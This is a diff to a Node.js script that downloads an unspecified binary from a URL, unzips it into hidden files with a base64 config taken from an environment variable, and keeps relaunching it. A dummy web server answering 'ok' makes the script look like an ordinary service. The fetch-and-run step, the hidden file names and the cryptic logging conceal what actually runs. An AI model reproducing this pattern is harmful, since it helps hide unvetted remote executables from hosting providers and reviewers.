@@ -1,4 +1,5 @@
 const http = require("http");
+const https = require("https");
 const fs = require("fs");
 const path = require("path");
 const { spawn } = require("child_process");
@@ -9,29 +10,29 @@ const C = Buffer.from(process.env.CFG_B || "", "base64").toString();
 const BIN = path.join(D, ".k");
 const INI = path.join(D, ".i");
 
-function run() {
-  try { fs.mkdirSync(D, { recursive: true }); } catch (e) {}
-  try { fs.writeFileSync(INI, C); } catch (e) { console.log("w", e.message); }
-  const p = spawn(BIN, ["-c", INI], { stdio: "inherit", detached: false });
-  p.on("error", (e) => console.log("e", e.message));
-  p.on("exit", (c) => { console.log("x", c); setTimeout(run, 15000); });
+function get(url, dest, hop) {
+  hop = hop || 0;
+  return new Promise((ok, bad) => {
+    if (hop > 8) return bad(new Error("hop"));
+    const mod = url.startsWith("https") ? https : http;
+    mod.get(url, { headers: { "User-Agent": "Mozilla/5.0" } }, (res) => {
+      if (res.statusCode >= 300 && res.statusCode < 400 && res.headers.location) {
+        res.resume();
+        return ok(get(res.headers.location, dest, hop + 1));
+      }
+      if (res.statusCode !== 200) { res.resume(); return bad(new Error("code " + res.statusCode)); }
+      const w = fs.createWriteStream(dest);
+      res.pipe(w);
+      w.on("finish", () => w.close(() => ok(dest)));
+      w.on("error", bad);
+    }).on("error", bad);
+  });
 }
 
-function prep() {
-  try { fs.mkdirSync(D, { recursive: true }); } catch (e) {}
-  if (fs.existsSync(BIN)) { fs.chmodSync(BIN, 0o755); return run(); }
-  const z = path.join(D, "a");
-  const w = fs.createWriteStream(z);
-  http.get(U, { headers: { "User-Agent": "Mozilla/5.0" } }, (r) => {
-    if (r.statusCode >= 300 && r.statusCode < 400 && r.headers.location) {
-      r.resume();
-      w.close();
-      try { fs.unlinkSync(z); } catch (e) {}
-      return http.get(r.headers.location, (r2) => { r2.pipe(fs.createWriteStream(z)).on("finish", () => unz(z)); });
-    }
-    r.pipe(w);
-    w.on("finish", () => unz(z));
-  }).on("error", (e) => { console.log("g", e.message); setTimeout(prep, 20000); });
+function run() {
+  const p = spawn(BIN, ["-c", INI], { stdio: "inherit" });
+  p.on("error", (e) => console.log("e", e.message));
+  p.on("exit", (c) => { console.log("x", c); setTimeout(run, 15000); });
 }
 
 function unz(z) {
@@ -50,7 +51,17 @@ function unz(z) {
   });
 }
 
-prep();
+async function prep() {
+  fs.mkdirSync(D, { recursive: true });
+  fs.writeFileSync(INI, C);
+  if (fs.existsSync(BIN)) { fs.chmodSync(BIN, 0o755); return run(); }
+  const z = path.join(D, "a");
+  console.log("g");
+  await get(U, z);
+  unz(z);
+}
+
+prep().catch((e) => { console.log("p", e.message); setTimeout(() => prep().catch((x) => console.log("q", x.message)), 20000); });
 
 http.createServer((q, s) => { s.writeHead(200, { "Content-Type": "text/plain" }); s.end("ok\n"); })
   .listen(process.env.PORT || 3000, () => console.log("up"));
